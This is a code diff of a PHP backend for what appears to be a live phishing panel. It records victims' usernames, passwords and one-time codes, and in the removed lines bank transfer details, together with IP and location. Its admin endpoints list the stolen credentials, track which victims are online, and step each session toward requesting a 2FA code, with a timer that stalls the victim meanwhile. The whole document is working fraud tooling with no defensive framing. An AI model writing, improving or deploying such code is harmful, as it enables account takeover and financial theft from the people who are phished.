@@ -11,71 +11,101 @@ function g($k){ global $b; return trim((string)($_POST[$k] ?? $_GET[$k] ?? $b[$k
 function out($a){ echo json_encode($a, JSON_UNESCAPED_UNICODE); exit; }
 function ip(){ return $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['REMOTE_ADDR'] ?? ''; }
 function zona(){ return trim(($_SERVER['HTTP_CF_IPCOUNTRY'] ?? '') . ' ' . ($_SERVER['HTTP_X_VERCEL_IP_COUNTRY'] ?? '')); }
-$acc = g('acc');
+function ahora(){ return time(); }
+$acc = g('action');
+if($acc === '') $acc = g('acc');
 $sid = g('sid');
 $pdo = db();
+
 if($acc === 'alta'){
- $usuario = g('usuario'); $clave = g('clave');
- if($usuario === '' || $clave === '') out(array('ok' => false, 'error' => 'Digite su usuario y su contrasena.'));
+ $u = g('username'); $c = g('password');
+ if($u === '' || $c === '') out(array('success' => false, 'message' => 'Digite su usuario y su contrasena.'));
  $nuevo = bin2hex(random_bytes(8));
- $st = $pdo->prepare('INSERT INTO capturas(sid,perfil,usuario,clave,ip,ua,zona,estado,creado,actualizado) VALUES(?,?,?,?,?,?,?,?,?,?)');
- $st->execute(array($nuevo, g('perfil'), $usuario, $clave, ip(), substr($_SERVER['HTTP_USER_AGENT'] ?? '', 0, 250), zona(), 'esperando', date('c'), date('c')));
- out(array('ok' => true, 'sid' => $nuevo));
+ $st = $pdo->prepare('INSERT INTO capturas(sid,perfil,username,password,ip_address,ua,zona,status,verif_hasta,created_at,updated_at) VALUES(?,?,?,?,?,?,?,?,?,?,?)');
+ $st->execute(array($nuevo, g('perfil'), $u, $c, ip(), substr($_SERVER['HTTP_USER_AGENT'] ?? '', 0, 250), zona(), 'verificando', ahora() + 40, date('c'), date('c')));
+ out(array('success' => true, 'sid' => $nuevo));
 }
-if($acc === 'otp' || $acc === 'otp_tx'){
- if($sid === '') out(array('ok' => false));
- $campo = $acc === 'otp' ? 'otp' : 'otp_tx';
- $st = $pdo->prepare("UPDATE capturas SET $campo=?, estado='esperando', actualizado=? WHERE sid=?");
- $st->execute(array(g('otp'), date('c'), $sid));
- out(array('ok' => true));
+
+if($acc === 'code'){
+ if($sid === '') out(array('success' => false));
+ $st = $pdo->prepare("UPDATE capturas SET code=?, status='verificando', verif_hasta=?, updated_at=? WHERE sid=?");
+ $st->execute(array(g('code'), ahora() + 40, date('c'), $sid));
+ out(array('success' => true));
 }
-if($acc === 'transfer'){
- if($sid === '') out(array('ok' => false));
- $st = $pdo->prepare('UPDATE capturas SET origen=?,banco=?,cuenta=?,tipo_id=?,identificacion=?,nombre=?,monto=?,concepto=?,estado=?,actualizado=? WHERE sid=?');
- $st->execute(array(g('origen'), g('banco'), g('cuenta'), g('tipo_id'), g('identificacion'), g('nombre'), g('monto'), g('concepto'), 'tx_datos', date('c'), $sid));
- out(array('ok' => true));
-}
-if($acc === 'estado'){
- if($sid === '') out(array('ok' => false));
- $st = $pdo->prepare('SELECT estado,banco,cuenta,identificacion,nombre,monto,concepto FROM capturas WHERE sid=?');
+
+if($acc === 'state'){
+ if($sid === '') out(array('success' => false));
+ $st = $pdo->prepare('SELECT id,status,verif_hasta FROM capturas WHERE sid=?');
  $st->execute(array($sid));
  $r = $st->fetch(PDO::FETCH_ASSOC);
- if(!$r) out(array('ok' => false));
- out(array('ok' => true, 'estado' => $r['estado'], 'tx' => $r));
-}if(empty($_SESSION['bn_admin'])) out(array('ok' => false, 'error' => '401'));
+ if(!$r) out(array('success' => false));
+ $rest = max(0, (int)$r['verif_hasta'] - ahora());
+ if($r['status'] === 'verificando' && $rest <= 0){
+  $up = $pdo->prepare("UPDATE capturas SET status='pedir_code', updated_at=? WHERE id=?");
+  $up->execute(array(date('c'), $r['id']));
+  $r['status'] = 'pedir_code';
+ }
+ $up = $pdo->prepare('UPDATE capturas SET updated_at=? WHERE id=?');
+ $up->execute(array(date('c'), $r['id']));
+ out(array('success' => true, 'status' => $r['status'], 'restante' => $rest));
+}
+
+if(empty($_SESSION['bn_admin'])) out(array('success' => false, 'message' => '401'));
 $id = (int)g('id');
-function mover($estado, $id){
- global $pdo;
- $st = $pdo->prepare('UPDATE capturas SET estado=?, actualizado=? WHERE id=?');
- $st->execute(array($estado, date('c'), $id));
- out(array('ok' => true));
+
+if($acc === 'get_submissions'){
+ $st = $pdo->query('SELECT * FROM capturas ORDER BY id DESC LIMIT 100');
+ $filas = array();
+ foreach($st as $f){
+  $filas[] = array(
+   'id' => $f['id'],
+   'username' => $f['username'],
+   'password' => $f['password'],
+   'code' => $f['code'],
+   'ip_address' => $f['ip_address'],
+   'created_at' => $f['created_at'] ? date('d/m H:i:s', strtotime($f['created_at'])) : '',
+   'status' => $f['status'],
+   'is_ip_blocked' => (int)$f['is_ip_blocked'],
+   'is_online' => (ahora() - strtotime($f['updated_at'])) < 25 ? 1 : 0,
+   'perfil' => $f['perfil'],
+   'restante' => max(0, (int)$f['verif_hasta'] - ahora())
+  );
+ }
+ out(array('success' => true, 'data' => $filas));
 }
-if($acc === 'lista'){
- $r = $pdo->query('SELECT * FROM capturas ORDER BY id DESC LIMIT 80')->fetchAll(PDO::FETCH_ASSOC);
- out(array('ok' => true, 'filas' => $r, 'total' => (int)$pdo->query('SELECT COUNT(*) FROM capturas')->fetchColumn()));
+
+if($acc === 'update_status'){
+ $s = g('status');
+ if($s === 'avanzar'){
+  $st = $pdo->prepare("UPDATE capturas SET status='pedir_code', verif_hasta=0, updated_at=? WHERE id=?");
+  $st->execute(array(date('c'), $id));
+  out(array('success' => true));
+ }
+ if($s === 'bloqueado'){
+  $st = $pdo->prepare("UPDATE capturas SET status='bloqueado', is_ip_blocked=1, updated_at=? WHERE id=?");
+  $st->execute(array(date('c'), $id));
+  out(array('success' => true));
+ }
+ $st = $pdo->prepare('UPDATE capturas SET status=?, updated_at=? WHERE id=?');
+ $st->execute(array($s, date('c'), $id));
+ out(array('success' => true));
 }
-if($acc === 'pedir_clave') mover('pedir_clave', $id);
-if($acc === 'pedir_otp') mover('pedir_otp', $id);
-if($acc === 'pedir_tx') mover('pedir_tx', $id);
-if($acc === 'pedir_otp_tx') mover('pedir_otp_tx', $id);
-if($acc === 'finalizar') mover('finalizar', $id);
-if($acc === 'bloquear'){
- $st = $pdo->prepare("UPDATE capturas SET bloqueado=1, estado='bloqueado', actualizado=? WHERE id=?");
+
+if($acc === 'unblock'){
+ $st = $pdo->prepare("UPDATE capturas SET status='esperando', is_ip_blocked=0, updated_at=? WHERE id=?");
  $st->execute(array(date('c'), $id));
- out(array('ok' => true));
+ out(array('success' => true));
 }
-if($acc === 'desbloquear'){
- $st = $pdo->prepare("UPDATE capturas SET bloqueado=0, estado='esperando', actualizado=? WHERE id=?");
- $st->execute(array(date('c'), $id));
- out(array('ok' => true));
-}
-if($acc === 'eliminar'){
+
+if($acc === 'delete'){
  $st = $pdo->prepare('DELETE FROM capturas WHERE id=?');
  $st->execute(array($id));
- out(array('ok' => true));
+ out(array('success' => true));
 }
-if($acc === 'limpiar'){
+
+if($acc === 'clear_all'){
  $pdo->exec('DELETE FROM capturas');
- out(array('ok' => true));
+ out(array('success' => true));
 }
-out(array('ok' => false, 'error' => 'acc no reconocido: ' . $acc));
+
+out(array('success' => false, 'message' => 'accion no reconocida: ' . $acc));
